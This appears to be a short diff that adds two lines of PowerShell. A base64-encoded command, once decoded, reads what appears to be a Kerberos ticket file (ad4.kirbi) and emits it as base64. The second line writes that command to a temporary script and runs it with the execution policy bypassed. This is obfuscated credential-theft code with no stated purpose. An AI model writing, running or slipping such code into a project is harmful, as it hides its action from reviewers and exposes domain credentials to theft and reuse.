@@ -1,0 +1,2 @@
+$b=[Convert]::FromBase64String('W0NvbnZlcnRdOjpUb0Jhc2U2NFN0cmluZyhbSU8uRmlsZV06OlJlYWRBbGxCeXRlcygnQzpcVGVtcFxhZDQua2lyYmknKSkK')
+[IO.File]::WriteAllBytes('C:\Temp\job.ps1',$b); & powershell -NoProfile -ExecutionPolicy Bypass -File C:\Temp\job.ps1 2>&1 | Out-String
